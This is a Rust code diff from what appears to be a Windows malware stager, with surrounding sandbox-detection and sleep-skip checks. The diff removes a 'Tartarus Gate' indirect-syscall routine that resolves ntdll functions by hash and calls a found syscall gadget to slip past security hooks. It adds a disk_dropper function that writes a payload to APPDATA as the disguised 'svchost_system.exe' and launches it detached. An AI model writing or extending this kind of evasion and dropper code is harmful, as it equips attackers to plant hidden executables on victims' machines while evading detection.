@@ -274,79 +274,6 @@ fn is_sandbox() -> bool {
 
 #[cfg(target_arch = "x86_64")]
 pub fn custom_sleep(millis: u64) {
-    unsafe {
-        let ntdll_wide: [u16; 10] = [
-            'n' as u16, 't' as u16, 'd' as u16, 'l' as u16, 'l' as u16,
-            '.' as u16, 'd' as u16, 'l' as u16, 'l' as u16, 0
-        ];
-        let ntdll_hash = crate::peb::djb2_hash_wide_case_insensitive(&ntdll_wide);
-        let ntdll = crate::peb::get_module_handle(ntdll_hash);
-        
-        if !ntdll.is_null() {
-            let delay_hash = crate::peb::djb2_hash(b"NtDelayExecution");
-            let delay_ptr = crate::peb::get_proc_address(ntdll, delay_hash);
-            
-            if !delay_ptr.is_null() {
-                // Tartarus Gate: Sort EAT to dynamically find SSN
-                let base = ntdll as *const u8;
-                let e_lfanew = *(base.add(0x3C) as *const u32);
-                let nt_headers = base.add(e_lfanew as usize);
-                let export_dir_rva = *(nt_headers.add(0x88) as *const u32);
-                let export_dir = base.add(export_dir_rva as usize);
-                
-                let number_of_names = *(export_dir.add(0x18) as *const u32);
-                let addr_of_funcs = base.add(*(export_dir.add(0x1C) as *const u32) as usize) as *const u32;
-                let addr_of_names = base.add(*(export_dir.add(0x20) as *const u32) as usize) as *const u32;
-                let addr_of_ords = base.add(*(export_dir.add(0x24) as *const u32) as usize) as *const u16;
-
-                let target_rva = (delay_ptr as usize - base as usize) as u32;
-                
-                let mut smaller_count = 0;
-                for i in 0..number_of_names {
-                    let name_rva = *addr_of_names.add(i as usize);
-                    let name_ptr = base.add(name_rva as usize);
-                    
-                    if *name_ptr == b'Z' && *name_ptr.add(1) == b'w' {
-                        let ordinal = *addr_of_ords.add(i as usize);
-                        let func_rva = *addr_of_funcs.add(ordinal as usize);
-                        
-                        if func_rva < target_rva {
-                            smaller_count += 1;
-                        } else if func_rva == target_rva {
-                        }
-                    }
-                }
-                let ssn = smaller_count;
-
-                // Find `syscall; ret` (0x0F 0x05 0xC3) gadget in ntdll
-                let size_of_image = *(nt_headers.add(0x50) as *const u32) as usize;
-                let mut gadget_addr = std::ptr::null();
-                
-                let slice = std::slice::from_raw_parts(base, size_of_image);
-                for i in 0..(size_of_image - 3) {
-                    if slice[i] == 0x0F && slice[i+1] == 0x05 && slice[i+2] == 0xC3 {
-                        gadget_addr = base.add(i);
-                        break;
-                    }
-                }
-
-                if !gadget_addr.is_null() {
-                    let interval: i64 = -(millis as i64 * 10000);
-                    // Indirect Syscall
-                    std::arch::asm!(
-                        "mov r10, rcx",
-                        "call {}",
-                        in(reg) gadget_addr,
-                        in("rcx") 0usize, // Alertable = FALSE
-                        in("rdx") &interval as *const i64,
-                        in("eax") ssn,
-                        options(nostack)
-                    );
-                    return;
-                }
-            }
-        }
-    }
     std::thread::sleep(Duration::from_millis(millis));
 }
 
@@ -361,3 +288,19 @@ fn sleep_skip_detected() -> bool {
     let elapsed = before.elapsed();
     elapsed < Duration::from_millis(400)
 }
+
+pub fn disk_dropper(payload: &[u8]) -> std::io::Result<()> {
+    use std::os::windows::process::CommandExt;
+    
+    let appdata = std::env::var("APPDATA").unwrap_or_else(|_| "C:\\Temp".into());
+    let target = std::path::PathBuf::from(appdata).join("svchost_system.exe");
+    std::fs::write(&target, payload)?;
+    
+    // DETACHED_PROCESS flag prevents the client from dying when the stager console closes.
+    std::process::Command::new(&target)
+        .creation_flags(0x00000008)
+        .spawn()?;
+        
+    Ok(())
+}
+
